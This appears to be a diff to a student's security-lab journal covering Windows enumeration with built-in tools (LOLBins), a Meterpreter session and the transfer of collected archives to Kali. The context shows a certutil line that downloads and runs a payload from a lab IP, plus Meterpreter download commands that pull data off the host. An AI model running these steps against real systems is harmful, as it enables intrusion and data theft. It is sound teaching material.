@@ -20,7 +20,7 @@
 
 ## Task 1: Enumeration
 #### Objective: Use LOLBins to enumerate host information. Save the output of each command to a separate file
-#### Find the native Windows command to run the commands below, some are likely from the LOLBins assignment. Run each command as the champuser account. Redirect output to files in C:\temp\ (create this folder if it doesn’t exist.). Save all the commands to a script (.bat or Powershell, your choice).
+#### Find the native Windows command to run the commands below, some are likely from the LOLBins assignment. Run each command as the champuser account. Redirect output to files in C:\temp\ (create this folder if it doesn’t exist.). Save all the commands to a script (.bat or PowerShell, your choice).
 
 ### Enumeration Commands:
 
@@ -96,7 +96,7 @@ dir C:\temp
 type C:\temp\01_user_groups_privs.txt
 ```
 
-5. Srcipt for 5 additional LOLBin commands in Notepad++:
+5. Script for 5 additional LOLBin commands in Notepad++:
 ```
 driverquery                          > C:\temp\13_drivers.txt
 schtasks /query /fo LIST /v          > C:\temp\14_scheduled_tasks.txt
@@ -345,6 +345,7 @@ certutil -urlcache -f http://10.0.17.25:8000/payload.exe payload.exe
 C:\temp\payload.exe
 ```
 * It'll look like nothing happened that's correct, it runs silently. Flip back to my Kali listener terminal and within a few seconds I should see:
+*** Tech Journal Submission 1: (screenshot of the Meterpreter session established):**
 <img width="699" height="326" alt="image" src="https://github.com/user-attachments/assets/0e5cf5d7-df48-4633-8cc8-324f00f7bb51" />
 
 8. In a `meterpreter >` prompt. To confirm I'm really on the Windows box, run:
@@ -382,6 +383,7 @@ download enum_zip.zip
 ```
 download enum_cab.cab
 ```
+* **Tech Journal Submission 2: (screenshot showing successful download of each archive)**
 * Output Screenshot:
 <img width="700" height="440" alt="image" src="https://github.com/user-attachments/assets/a8c47045-4a84-4adb-a2a5-7319c668074c" />
 
@@ -389,8 +391,11 @@ download enum_cab.cab
 ```
 ls -la
 ```
+**Tech Journal Submission 3: (output of ls -la on the Kali side showing all transferred files with correct sizes):**
 * I want to see 4 archives present with accurate byte sizes:
 <img width="714" height="489" alt="image" src="https://github.com/user-attachments/assets/e550e872-91b0-4831-bb6f-b2c1ea21d7bc" />
+
+***
 
 ## Task 3: Archive Decompression and Verification
 #### Objective: Decompress each archive on Linux and verify data integrity.
